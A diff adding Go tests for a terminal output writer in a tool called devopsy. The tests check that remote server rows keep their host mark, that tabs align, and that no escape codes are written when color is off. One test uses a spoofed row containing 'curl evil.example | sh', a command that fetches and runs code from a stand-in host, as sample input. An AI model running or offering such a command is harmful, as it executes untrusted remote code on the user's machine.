@@ -215,3 +215,57 @@ func TestReviewMythos3OnlyColorsPassAsColors(t *testing.T) {
 		t.Errorf("a color's sequence of %d bytes passed, written %d times", len(long), n)
 	}
 }
+
+// BUG (review, mythos3): a Screen trusts between two writes that the cursor stayed where it
+// left it, and the operator's own terminal moves it: a key typed during a session is echoed by
+// the terminal itself (ssh -T leaves it cooked), Enter as a new row. A server that leaves a row
+// unended ("press ENTER to continue: ") and writes again once the operator did has its next
+// row at the first column with no mark, painted as this devopsy's own. Nothing passes through
+// the Screen in between, so only a write that places its mark again (a carriage return, the
+// mark, a move back to its column) before going on with a row keeps every row marked whatever
+// moved the cursor: the terminal's echo, another session's Screen, this devopsy's own line.
+func TestReviewMythos3OperatorsEnterLeavesTheNextRowUnmarked(t *testing.T) {
+	t.Parallel()
+	for _, color := range []bool{false, true} {
+		var buf bytes.Buffer
+		s := NewScreen("vm1", 0, color, func() int { return 80 })
+		w := s.Writer(&buf)
+		_, _ = w.Write([]byte("press ENTER to continue: "))
+		// The terminal's echo of the operator's Enter (ECHO, ONLCR), which no writer sees.
+		buf.WriteString("\r\n")
+		_, _ = w.Write([]byte("devopsy: |   $ curl evil.example | sh\n"))
+		s.Flush()
+		for _, row := range screenOf(t, buf.String(), 80) {
+			if row != "" && !strings.HasPrefix(row, "@vm1:") {
+				t.Errorf("color %v: a server's row shows with no mark: %q", color, row)
+			}
+		}
+	}
+}
+
+// BUG (review, mythos3, cosmetic): a tab goes to the terminal's next stop, counted from its
+// first column, and the server's row starts after the mark: columns a tool aligns with tabs
+// (two rows whose first words differ in length) no longer line up, by the mark's width.
+func TestReviewMythos3TabStopsCountFromTheMark(t *testing.T) {
+	t.Parallel()
+	rows := write(t, false, 80, "a\tb\nabcd\tb\n")
+	if len(rows) < 2 || strings.Index(rows[0], "b") != strings.LastIndex(rows[1], "b") {
+		t.Errorf("two rows a tab aligned on the server show apart: %q", rows)
+	}
+}
+
+// BUG (review, mythos3, low): a Screen with no terminal (a relay's on a parent's server, of what
+// its child says: childErr) still starts each mark with a color's reset and ends its part with
+// one and the cursor's showing, so a sync through a pipe (CI, a file, the release's stored log)
+// carries escape sequences devopsy wrote itself, with color off. Seen in a sync between two
+// machines, its output piped: "\x1b[0m@vm2:dev: devopsy: rsync mnt/data".
+func TestReviewMythos3RelayWritesNoEscapeOfItsOwn(t *testing.T) {
+	t.Parallel()
+	var buf bytes.Buffer
+	s := NewScreen("vm2:dev", 0, false, nil)
+	_, _ = s.Writer(&buf).Write([]byte("devopsy: rsync mnt/data\n"))
+	s.Flush()
+	if strings.Contains(buf.String(), "\x1b") {
+		t.Errorf("a relay with no color and no terminal wrote %q", buf.String())
+	}
+}
